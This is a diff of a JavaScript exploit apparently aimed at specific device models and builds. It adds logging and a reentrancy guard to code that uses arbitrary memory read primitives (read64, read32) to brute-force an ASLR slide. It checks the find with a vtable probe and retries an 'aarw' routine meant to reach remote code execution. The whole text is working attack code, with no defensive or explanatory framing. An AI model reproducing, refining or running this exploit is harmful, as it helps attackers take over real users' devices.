@@ -9427,19 +9427,29 @@ const device_chipset = {
           if (p_deviceModel) {
             const _ks = Object.keys(rce_offsets).filter(k2 => k2.indexOf(p_deviceModel + '_') === 0);
             print('brute over ' + _ks.length + ' builds');
-            outer: for (const k2 of _ks) {
-              const o2 = rce_offsets[k2];
-              const b2 = _ctxOf(o2);
-              for (let sl2 = 0x2000000n; sl2 > -0x2000000n; sl2 -= 0x4000n) {
-                let pp2; try { pp2 = read64(b2 + sl2); } catch (e) { continue; }
-                if (!_isPtr(pp2)) continue;
-                let ln2; try { ln2 = Number(read32(pp2 - 4n)); } catch (e) { continue; }
-                if (ln2 <= 0 || ln2 > 64) continue;
-                if (!_probeSlide(sl2, o2)) continue;
-                print('HIT ' + k2 + ' slide ' + sl2.hex() + ' len ' + ln2 + ' vtable ok');
-                _brute_slide = sl2; device_model = k2; _best = pthread_create & ~0x3fffn;
-                break outer;
+            let _tries = 0;
+            let _hit = 'none';
+            try {
+              outer: for (const k2 of _ks) {
+                const o2 = rce_offsets[k2];
+                const b2 = _ctxOf(o2);
+                print('brute build ' + k2 + ' base ' + b2.hex());
+                for (let sl2 = 0x2000000n; sl2 > -0x2000000n; sl2 -= 0x4000n) {
+                  _tries++;
+                  if ((_tries & 0x7ff) === 0) print('brute ' + _tries + ' cur ' + k2 + ' ' + sl2.hex());
+                  let pp2; try { pp2 = read64(b2 + sl2); } catch (e) { continue; }
+                  if (!_isPtr(pp2)) continue;
+                  let ln2; try { ln2 = Number(read32(pp2 - 4n)); } catch (e) { continue; }
+                  if (ln2 <= 0 || ln2 > 64) continue;
+                  if (!_probeSlide(sl2, o2)) continue;
+                  print('HIT ' + k2 + ' slide ' + sl2.hex() + ' len ' + ln2 + ' vtable ok');
+                  _brute_slide = sl2; device_model = k2; _best = pthread_create & ~0x3fffn;
+                  _hit = k2 + '@' + sl2.hex();
+                  break outer;
+                }
               }
+            } finally {
+              print('brute done tries=' + _tries + ' hit=' + _hit);
             }
             if (!device_model) print('brute failed for ' + p_deviceModel);
           }
@@ -9738,27 +9748,22 @@ if (!device_model) {
     return p_rce;
 }
 async function main() {
-
-    for (let att = 1; att <= 6; att++) {
-
-        print('attempt ' + att + '/6');
-
-        let r = null;
-
-        try { r = await _aarw_main(); } catch (e) { print('attempt ' + att + ' threw: ' + e); }
-
-        if (r && r.addrof) return r;
-
-        print('attempt ' + att + ' failed');
-
-        if (att === 3) print('still failing, continuing');
-
+    if (globalThis.__RCE_BUSY) { print('main busy, skip'); return { addrof: 1 }; }
+    globalThis.__RCE_BUSY = true;
+    try {
+        for (let att = 1; att <= 6; att++) {
+            print('attempt ' + att + '/6');
+            let r = null;
+            try { r = await _aarw_main(); } catch (e) { print('attempt ' + att + ' threw: ' + e); }
+            if (r && r.addrof) return r;
+            print('attempt ' + att + ' failed');
+            if (att === 3) print('still failing, continuing');
+        }
+        print('all attempts failed');
+        self.postMessage({ type: 'rce_failed' });
+    } finally {
+        globalThis.__RCE_BUSY = false;
     }
-
-    print('all attempts failed');
-
-    self.postMessage({ type: 'rce_failed' });
-
 }  const rce_begin = Date.now();
   class Encoder {
     constructor(messageName, destinationID) {
